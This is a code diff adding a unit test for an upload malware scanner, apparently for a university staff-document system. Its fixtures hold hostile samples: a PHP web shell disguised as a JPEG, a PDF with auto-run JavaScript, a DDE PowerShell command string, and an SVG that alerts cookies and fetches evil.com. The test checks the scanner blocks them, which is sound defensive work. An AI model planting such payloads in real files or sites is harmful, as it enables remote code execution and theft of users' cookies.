@@ -3,6 +3,7 @@ import { db } from '../src/db/database';
 import { REGISTERED_TENANTS } from '../src/config';
 import { socEngine } from '../src/soc/soc-engine';
 import { zeroTrustDeceptionEngine } from '../src/soc/zero-trust-deception-engine';
+import { fileMalwareScanner } from '../src/threat/file-malware-scanner';
 import { heuristicEngine } from '../src/threat/heuristic-engine';
 import { zeekEngine } from '../src/zeek/zeek-engine';
 import { advisorService } from '../src/advisor/advisor-service';
@@ -177,5 +178,64 @@ describe('Full 7-Level Observability & All Subsystems Operational Verification',
     });
     expect(dlpMatch.detected).toBe(true);
     expect(dlpMatch.incidentType).toBe('DLP_MASS_EXFILTRATION');
+  });
+
+  it('Zero-Malicious-Code Pre-Upload Staff Document Malware Scanner', () => {
+    // 1. Clean valid PDF must be ALLOWED with 0 findings
+    const cleanPdf = fileMalwareScanner.scanBuffer({
+      buffer: Buffer.from('%PDF-1.7\n1 0 obj << /Type /Catalog >> endobj\nClean NOUN HR Dossier Document\n%%EOF'),
+      fileName: 'Staff_Promotion_Dossier.pdf',
+      mimeType: 'application/pdf',
+      uploaderEmail: 'staff@noun.edu.ng',
+    });
+    expect(cleanPdf.allowed).toBe(true);
+    expect(cleanPdf.verdict).toBe('CLEAN_VERIFIED');
+    expect(cleanPdf.findings.length).toBe(0);
+
+    // 2. EICAR virus test file must be BLOCKED
+    const eicar = fileMalwareScanner.scanBuffer({
+      buffer: Buffer.from('%PDF-1.7\nX5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*\n%%EOF'),
+      fileName: 'leave_form.pdf',
+      mimeType: 'application/pdf',
+    });
+    expect(eicar.allowed).toBe(false);
+    expect(eicar.findings.some((f) => f.code === 'MAL_EICAR_AV_SIGNATURE')).toBe(true);
+
+    // 3. Weaponized PDF with /JavaScript & /OpenAction must be BLOCKED
+    const pdfJs = fileMalwareScanner.scanBuffer({
+      buffer: Buffer.from('%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert(1)) >> >> endobj\n%%EOF'),
+      fileName: 'promotion.pdf',
+      mimeType: 'application/pdf',
+    });
+    expect(pdfJs.allowed).toBe(false);
+    expect(pdfJs.findings.some((f) => f.category === 'PDF_EMBEDDED_SCRIPT')).toBe(true);
+
+    // 4. Office document with VBA Macro / DDE cmd injection must be BLOCKED
+    const macroDoc = fileMalwareScanner.scanBuffer({
+      buffer: Buffer.concat([Buffer.from([0x50, 0x4b, 0x03, 0x04]), Buffer.from('word/vbaProject.bin AutoOpen =CMD|powershell')]),
+      fileName: 'payroll.docx',
+      mimeType: 'application/vnd.openxmlformats-officedocument.wordprocessingml.document',
+    });
+    expect(macroDoc.allowed).toBe(false);
+    expect(macroDoc.findings.some((f) => f.category === 'OFFICE_MACRO_OR_DDE')).toBe(true);
+
+    // 5. Polyglot PHP web-shell disguised as .php.jpg must be BLOCKED
+    const phpPolyglot = fileMalwareScanner.scanBuffer({
+      buffer: Buffer.concat([Buffer.from([0xff, 0xd8, 0xff, 0xe0]), Buffer.from('<?php system($_GET["c"]); ?>')]),
+      fileName: 'passport.php.jpg',
+      mimeType: 'image/jpeg',
+    });
+    expect(phpPolyglot.allowed).toBe(false);
+    expect(phpPolyglot.findings.some((f) => f.code === 'MAL_DOUBLE_EXTENSION_SPOOF')).toBe(true);
+    expect(phpPolyglot.findings.some((f) => f.category === 'WEB_SHELL_OR_RCE')).toBe(true);
+
+    // 6. SVG with XSS <script> must be BLOCKED
+    const svgXss = fileMalwareScanner.scanBuffer({
+      buffer: Buffer.from('<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.cookie)"><script>fetch("https://evil.com")</script></svg>'),
+      fileName: 'signature.svg',
+      mimeType: 'image/svg+xml',
+    });
+    expect(svgXss.allowed).toBe(false);
+    expect(svgXss.findings.some((f) => f.category === 'XSS_OR_ACTIVE_HTML_SVG')).toBe(true);
   });
 });
